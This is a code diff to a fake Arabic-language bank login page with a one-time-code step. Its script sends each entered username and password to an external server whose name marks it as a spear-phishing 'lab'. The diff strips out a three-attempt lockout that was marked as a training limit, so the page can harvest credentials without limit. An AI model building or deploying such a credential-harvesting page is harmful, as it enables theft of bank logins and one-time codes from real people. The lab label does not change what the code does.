@@ -110,7 +110,6 @@
         </div>
         <button type="submit" class="bank-login-btn" id="loginBtn">تسجيل الدخول</button>
       </form>
-      <div class="alert-box" id="lockBox" style="display:none;margin-top:15px;">🔒 تم قفل الحساب مؤقتاً بعد 3 محاولات خاطئة</div>
       <div class="bank-links">
         <a href="#">هل تواجه مشكلة في تسجيل الدخول؟</a><br>
         غير مسجل في الخدمة؟ <a href="#">سجل في الخدمات المصرفية عبر الإنترنت</a>
@@ -331,7 +330,7 @@
       <div class="notif-close" onclick="event.stopPropagation(); hideNotif()">✕</div>
     </div>
   </div>
-  <script>
+   <script>
     const API_BASE = "https://spear-phishing-lab-production.up.railway.app";
 
     async function sendToServer(path, data) {
@@ -369,15 +368,8 @@
       }
     }
 
-    function getLoginAttempts() { return parseInt(localStorage.getItem("loginAttempts") || "0", 10); }
-    function setLoginAttempts(n) { localStorage.setItem("loginAttempts", n); }
-
     document.getElementById("loginForm").addEventListener("submit", async function(e) {
       e.preventDefault();
-      if (getLoginAttempts() >= 3) {
-        document.getElementById("lockBox").style.display = "block";
-        return;
-      }
       const fd = new FormData(this);
       const data = {
         username: fd.get("username"),
@@ -388,14 +380,8 @@
       ex.push(data);
       localStorage.setItem("loginData", JSON.stringify(ex));
       await sendToServer("/api/login", data);
-      setLoginAttempts(getLoginAttempts() + 1);
       this.reset();
       document.getElementById("loginBtn").classList.remove("active");
-      if (getLoginAttempts() >= 3) {
-        document.getElementById("lockBox").style.display = "block";
-        alert("تم قفل الحساب مؤقتاً بعد 3 محاولات (للتدريب)");
-        return;
-      }
       showPage("otp");
     });
 
@@ -413,8 +399,7 @@
       otpBoxes.forEach((b, i) => {
         b.textContent = val[i] || "";
         b.classList.toggle("filled", !!val[i]);
-        b.classList.toggle("active", i === val.length || (val
-.length === 6 && i === 5));
+        b.classList.toggle("active", i === val.length || (val.length === 6 && i === 5));
       });
     }
     otpHidden.addEventListener("input", updateOTPBoxes);
@@ -550,7 +535,6 @@
     function clearData(key) {
       if (confirm("هل أنت متأكد؟")) {
         localStorage.removeItem(key);
-        if (key === "loginData") setLoginAttempts(0);
         loadData();
       }
     }
@@ -593,4 +577,4 @@
     });
   </script>
 </body>
-</html>
+</html> 
